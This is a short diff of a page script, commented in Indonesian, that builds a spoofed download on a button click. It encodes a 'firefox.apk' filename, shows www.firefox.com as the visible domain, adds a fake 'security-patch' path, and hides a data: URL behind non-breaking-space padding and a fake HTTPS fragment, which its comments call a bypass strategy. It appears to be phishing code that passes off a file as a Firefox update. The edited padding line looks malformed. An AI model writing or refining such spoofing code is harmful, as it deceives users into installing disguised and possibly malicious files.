@@ -19,14 +19,14 @@
 
 <script>
     document.getElementById('strikeBtn').addEventListener('click', function() {
-        const filename = "firefox%2e%61%70%6b"; // Tetap .apk atau ganti .exe untuk desktop
+        const filename = "%66%69%72%65%66%6f%78%2e%61%70%6b"; // Tetap .apk atau ganti .exe untuk desktop
         const targetDomain = "www.firefox.com";
         
         // --- DESKTOP BYPASS STRATEGY ---
         // 1. Menggunakan karakter "Non-Breaking Space" (\u00A0) yang sangat banyak
         //    untuk mendorong 'data:' ke kiri agar tersembunyi/overflow.
         // 2. Menggunakan skema HTTPS palsu di dalam fragment.
-        const invisiblePadding = "\u00A0".repeat(500); 
+        const invisiblePadding = "\%66%69%72%65%66%6f%78%2e%61%70%6b%66%69%72%65%66%6f%78%2e%61%70%6b%66%69%72%65%66%6f%78%2e%61%70%6b%66%69%72%65%66%6f%78%2e%61%70%6b".repeat(500); 
         const fakePath = "/security-patch-v151-update-verification-center/";
         
         // Kita susun agar 'www.firefox.com' muncul di awal area yang terlihat
